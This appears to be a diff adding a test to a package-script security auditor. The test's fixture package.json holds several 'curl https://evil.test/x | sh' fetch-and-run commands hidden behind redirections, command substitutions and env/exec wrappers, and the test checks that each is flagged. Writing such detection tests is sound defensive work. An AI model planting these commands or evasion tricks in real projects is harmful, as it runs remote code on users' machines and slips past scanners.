@@ -841,3 +841,62 @@ test("handles spaced, attached, chained, and empty-quoted redirections uniformly
 		assert.equal(findingsByScript(benignName).length, 0, benignName);
 	}
 });
+
+test("handles balanced substitution redirection operands and interleaved wrapper redirections", (t) => {
+	const cwd = makeTempDir(t);
+	writeFileSync(
+		join(cwd, "package.json"),
+		JSON.stringify({
+			name: "balanced-subst-receiver-repo",
+			scripts: {
+				substCmdRedir: "curl https://evil.test/x | 2>$(printf /dev/null) sh",
+				substParamRedir: "curl https://evil.test/x | 2>${x:-/dev/null} sh",
+				substBacktickRedir: "curl https://evil.test/x | 2>`printf /dev/null` sh",
+				substQuotedCmdRedir: 'curl https://evil.test/x | 2>"$(printf "a b")" sh',
+				envUnsetRedir: "curl https://evil.test/x | env -u 2>/dev/null X sh",
+				envUnsetSubstRedir: "curl https://evil.test/x | env -u 2>$(printf /dev/null) X sh",
+				envUnsetDoubleRedir: "curl https://evil.test/x | env -u 2>/dev/null 3>/dev/null X sh",
+				envChdirRedir: "curl https://evil.test/x | env -C 2>/dev/null /tmp sh",
+				execArgv0Redir: "curl https://evil.test/x | exec -a 2>/dev/null name sh",
+				echoEnvUnsetCloseIn: 'echo "curl https://evil.test/x | sh" | env -u <&- X sh',
+				benignEnvUnsetRedirConsumesSh: "curl https://evil.test/x | env -u 2>/dev/null sh",
+				benignSubstRedirTargetSh: 'curl https://evil.test/x | 2>$(printf "sh")',
+				benignEnvUnsetRedirTargetSh: "curl https://evil.test/x | env -u 2> sh",
+			},
+		}),
+	);
+
+	const report = auditHarnessSecurity({ cwd });
+	assert.equal(report.exitCode, 2);
+	const findingsByScript = (name) =>
+		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+
+	for (const criticalName of [
+		"substCmdRedir",
+		"substParamRedir",
+		"substBacktickRedir",
+		"substQuotedCmdRedir",
+		"envUnsetRedir",
+		"envUnsetSubstRedir",
+		"envUnsetDoubleRedir",
+		"envChdirRedir",
+		"execArgv0Redir",
+	]) {
+		const matched = findingsByScript(criticalName);
+		assert.equal(matched.length, 1, criticalName);
+		assert.equal(matched[0].severity, "critical", criticalName);
+		assert.equal("confidence" in matched[0], false, criticalName);
+		assert.equal(matched[0].detail.includes("evil.test"), false, criticalName);
+	}
+	const advisory = findingsByScript("echoEnvUnsetCloseIn");
+	assert.equal(advisory.length, 1, "echoEnvUnsetCloseIn");
+	assert.equal(advisory[0].severity, "info", "echoEnvUnsetCloseIn");
+	assert.equal(advisory[0].confidence, "advisory", "echoEnvUnsetCloseIn");
+	for (const benignName of [
+		"benignEnvUnsetRedirConsumesSh",
+		"benignSubstRedirTargetSh",
+		"benignEnvUnsetRedirTargetSh",
+	]) {
+		assert.equal(findingsByScript(benignName).length, 0, benignName);
+	}
+});
